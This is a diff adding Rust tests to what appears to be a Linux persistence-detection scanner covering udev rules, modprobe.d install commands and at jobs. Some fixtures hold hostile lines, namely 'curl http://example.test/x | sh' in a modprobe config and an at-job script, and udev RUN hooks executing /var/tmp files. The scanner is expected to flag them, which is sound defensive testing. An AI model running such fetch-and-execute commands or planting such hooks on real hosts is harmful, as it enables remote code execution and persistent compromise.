@@ -690,3 +690,55 @@ fn the_program_apt_unpacks_its_lists_with_is_judged() {
     write(stock.path(), "/etc/apt/apt.conf.d/99z", "APT::Compressor::xz::Binary \"xz\";\n");
     assert!(!has(&rules(stock.path()), "PERS-APT-BIN"));
 }
+
+#[test]
+fn udev_rules_are_read_as_udev_reads_them() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/var/lib/dpkg/status", "");
+    write(
+        root,
+        "/etc/udev/rules.d/99-x.rules",
+        "ACTION==\"add\", RUN{program}+=\"/var/tmp/a\"\nACTION==\"add\", RUN += \"/var/tmp/b\"\nACTION==\"add\", \\\n  RUN+=\"/var/tmp/c\"\nACTION==\"add\", RUN{builtin}+=\"kmod load x\"\n",
+    );
+    write(root, "/usr/lib/udev/rules.d/99-new.rules", "ACTION==\"add\", RUN+=\"/usr/bin/true\"\n");
+    let found = rules(root);
+    assert_eq!(found.iter().filter(|(r, _)| r == "PERS-UDEV").count(), 3, "{found:?}");
+    assert!(found.contains(&("PERS-UDEV-UNOWNED".to_string(), Severity::Medium)), "{found:?}");
+}
+
+#[test]
+fn modprobe_commands_are_read_in_every_folder_and_form() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    write(root, "/var/lib/dpkg/status", "");
+    // a tab, and a command that looks harmless in a file no package ships
+    write(root, "/usr/lib/modprobe.d/x.conf", "install\tusb_storage /sbin/modprobe --ignore-install usb_storage\n");
+    write(root, "/usr/local/lib/modprobe.d/y.conf", "install foo \\\n  curl http://example.test/x | sh\n");
+    let opts = ScanOptions { modules: vec![ModuleId::Kernel, ModuleId::Persistence], ..ScanOptions::default() };
+    let report = run_scan(&SysRoot::new(root), &Config::default(), &opts, &|_| {});
+    let found: Vec<(&str, Severity)> = report
+        .findings
+        .iter()
+        .filter(|f| f.rule == "KERN-MODPROBE-CMD")
+        .map(|f| (f.rule.as_str(), f.severity))
+        .collect();
+    assert_eq!(found.len(), 2, "{found:?}");
+    assert!(found.iter().any(|f| f.1 >= Severity::High), "{found:?}");
+    assert!(found.iter().any(|f| f.1 == Severity::Medium), "{found:?}");
+    for path in ["/usr/lib/modprobe.d/x.conf", "/usr/local/lib/modprobe.d/y.conf"] {
+        assert!(report.inventory.persistence_files.contains_key(path), "{path}");
+    }
+}
+
+#[test]
+fn an_at_job_gives_one_finding() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    write(
+        dir.path(),
+        "/var/spool/cron/atjobs/a0003",
+        "#!/bin/sh\nexport X\ncd /tmp && curl http://example.test/x | sh\n",
+    );
+    let found = rules(dir.path());
+    assert_eq!(found.iter().filter(|(r, _)| r == "PERS-CRON-CMD" || r == "PERS-AT-CMD").count(), 1, "{found:?}");
+}
